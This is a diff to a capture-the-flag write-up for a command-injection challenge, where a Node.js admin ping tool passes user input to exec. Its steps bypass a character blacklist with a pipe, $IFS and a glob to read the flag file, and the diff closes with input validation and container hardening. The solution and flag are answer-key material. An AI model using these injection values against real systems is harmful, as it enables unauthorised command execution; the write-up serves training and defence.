@@ -1,11 +1,11 @@
 # Challenge 3 - Server Check (Injection, hard)
 
 **Goal:** make the admin network tool run another command than `ping`.
-**Flag:** `CMCTF{p1p3s_4nd_1fs_b34t_bl4ckl1sts}` (file `/tmp/flag_s3rv3r.txt` in the container).
+**Flag:** `CMCTF{p1p3s_4nd_1fs_b34t_bl4ckl1sts}` (file `/tmp/flag_s3rv3r.txt` in the `admin-tools` container).
 
 ## Vulnerability
 
-`controllers/adminController.js` runs:
+The admin page sends `host` to `tools/ping.js`, which runs:
 
 ```js
 exec(`ping -c 1 ${host}`)
@@ -21,10 +21,10 @@ first. It is linked in the menu for admins and listed in `robots.txt`.
 
 1. Log in as admin (challenge 1) and open `/admin/tools`.
 2. `127.0.0.1;id` is refused: `Forbidden input detected: ";"`.
-3. A pipe is not on the list: `127.0.0.1|id` prints `uid=1001(shop) ...`. The output of the
+3. A pipe is not on the list: `127.0.0.1|id` prints `uid=1001(tools) ...`. The output of the
    second command is shown in the result box.
 4. Spaces are refused, but the shell variable `$IFS` expands to whitespace:
-   `127.0.0.1|ls$IFS/tmp` lists `campusmart.db` and `flag_s3rv3r.txt`.
+   `127.0.0.1|ls$IFS/tmp` lists `flag_s3rv3r.txt`.
 5. `cat` and `flag` are refused. Use another reader and a glob:
    ```
    127.0.0.1|head$IFS/tmp/fl*
@@ -44,4 +44,5 @@ with Docker: on Windows `exec` uses `cmd.exe` and `$IFS` does not exist).
   (`net.isIP(host)` or `/^[a-z0-9.-]{1,253}$/i`).
 - Defence in depth (already in `docker-compose.yml`): non-root user, read-only filesystem,
   no capabilities, `no-new-privileges`, and a network with no route to the outside, so a
-  shell in the container cannot reach anything else.
+  shell in the container cannot reach anything else. The command also runs in a container of its
+  own, without the code, the database or the other flags of the shop.
